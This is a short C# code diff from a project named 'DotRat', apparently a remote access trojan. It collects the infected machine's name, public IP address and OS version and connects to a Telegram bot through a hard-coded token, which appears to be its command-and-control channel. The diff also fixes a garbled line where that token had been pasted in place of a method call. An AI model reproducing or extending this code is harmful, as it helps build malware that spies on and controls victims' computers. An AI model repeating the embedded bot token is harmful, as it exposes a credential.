@@ -63,9 +63,9 @@ namespace DotRat
 
             // Obtener información de la instancia
             string pcName = Environment.MachineName;
-            string ipAddress = await 9210032365:AAG8fMbkIVc75NUheRJ6H8g3BnIiachYxQk();
+            string ipAddress = await GetPublicIPAddress();
             string operatingSystem = Environment.OSVersion.ToString();
-
+            
             // Crear una instancia de InstanceInfo y agregarla a la lista
 
             botClient = new TelegramBotClient("9210032365:AAG8fMbkIVc75NUheRJ6H8g3BnIiachYxQk");
